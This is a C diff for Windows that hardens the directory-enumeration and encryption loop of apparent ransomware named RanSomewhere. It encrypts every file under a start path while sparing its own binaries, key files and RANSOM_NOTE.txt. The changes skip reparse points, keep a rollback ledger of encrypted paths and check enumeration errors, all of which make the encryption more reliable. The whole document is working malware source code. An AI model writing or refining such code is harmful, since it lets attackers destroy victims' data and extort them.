@@ -66,6 +66,7 @@ int encrypt(const char *filepath, const unsigned char *key) {
 
 int enumerate(const char *start_path, const unsigned char *key) {
     int err = ERR_SUCCESS;
+    long long ledger_size = 0;
     if (!start_path || !key) {
         err = ERR_INVALID_ARG;
         return err;
@@ -75,6 +76,12 @@ int enumerate(const char *start_path, const unsigned char *key) {
         path_stack_free(&stack);
         err = ERR_MEMORY_ALLOC;
         return err;
+    }
+    ledger_size = get_paths_size();
+    if (ledger_size < 0) {
+        printf("Failed to read .paths.txt\n");
+        path_stack_free(&stack);
+        return ERR_GENERAL;
     }
     while (stack.size > 0) {
         char *path = path_stack_pop(&stack);
@@ -100,6 +107,8 @@ int enumerate(const char *start_path, const unsigned char *key) {
             if (_snprintf_s(full_path, sizeof(full_path), _TRUNCATE, "%s\\%s", path, find_data.cFileName) == -1) {
                 continue;
             }
+            if (find_data.dwFileAttributes & FILE_ATTRIBUTE_REPARSE_POINT)
+                continue;
             if (find_data.dwFileAttributes & FILE_ATTRIBUTE_DIRECTORY) {
                 if (path_stack_push(&stack, full_path) != ERR_SUCCESS) {
                     path_stack_free(&stack);
@@ -111,15 +120,39 @@ int enumerate(const char *start_path, const unsigned char *key) {
             } else {
                 const char *basename = strrchr(full_path, '\\');
                 basename = basename ? basename + 1 : full_path;
-                if (strcmp(basename, ".paths.txt") != 0 && strcmp(basename, "README.txt") != 0) {
-                    if (encrypt(full_path, key) == ERR_SUCCESS) {
-                        append_to_paths(full_path);
+                if (_stricmp(basename, ".paths.txt") != 0 && _stricmp(basename, ".paths.done") != 0 &&
+                    _stricmp(basename, "RANSOM_NOTE.txt") != 0 &&
+                    _stricmp(basename, "key.enc") != 0 && _stricmp(basename, "verify.enc") != 0 &&
+                    _stricmp(basename, "config.ini") != 0 && _stricmp(basename, "RanSomewhere.exe") != 0 &&
+                    _stricmp(basename, "Decrypt.exe") != 0) {
+                    if (append_to_paths(full_path) != ERR_SUCCESS) {
+                        if (truncate_paths(ledger_size) != ERR_SUCCESS)
+                            printf("Failed to roll back %s\n", full_path);
+                        printf("Failed to record %s\n", full_path);
+                        path_stack_free(&stack);
+                        FindClose(h_find);
+                        free(path);
+                        return ERR_GENERAL;
+                    }
+                    if (encrypt(full_path, key) != ERR_SUCCESS) {
+                        if (truncate_paths(ledger_size) != ERR_SUCCESS) {
+                            printf("Failed to roll back %s\n", full_path);
+                            path_stack_free(&stack);
+                            FindClose(h_find);
+                            free(path);
+                            return ERR_GENERAL;
+                        }
+                    } else {
+                        ledger_size += (long long)strlen(full_path) + 1;
                     }
                 }
             }
         } while (FindNextFileA(h_find, &find_data));
+        DWORD find_err = GetLastError();
         FindClose(h_find);
         free(path);
+        if (find_err != ERROR_NO_MORE_FILES)
+            err = ERR_GENERAL;
     }
     path_stack_free(&stack);
     return err;
